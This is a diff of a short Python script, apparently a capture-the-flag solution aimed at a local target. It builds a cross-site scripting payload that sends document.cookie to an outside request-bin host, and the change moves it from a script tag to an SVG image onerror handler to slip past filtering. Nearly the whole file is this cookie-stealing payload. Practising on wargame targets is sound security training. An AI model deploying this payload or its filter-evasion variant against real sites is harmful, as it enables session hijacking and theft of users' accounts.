@@ -1,12 +1,18 @@
 import requests
 
 TARGET = "http://localhost:8080"
-BIN = "https://qbbjqag.request.dreamhack.games"
+BIN = "https://hrmzvpi.request.dreamhack.games"
 
-js = f'fetch("{BIN}/?c=" + encodeURIComponent(document.cookie))'
+js = f"fetch('{BIN}/?c=' + encodeURIComponent(document.cookie))"   
+
+# svg = (
+#     '<svg xmlns="http://www.w3.org/2000/svg">' + '<script>' + js + '</script>' + '</svg>'
+# )
 
 svg = (
-    '<svg xmlns="http://www.w3.org/2000/svg">' + '<script>' + js + '</script>' + '</svg>'
+    '<svg xmlns="http://www.w3.org/2000/svg">'
+        '<image href="???" onerror="' + js + '"/>'
+    '</svg>'
 )
 
 print("[+] SVG:", svg)
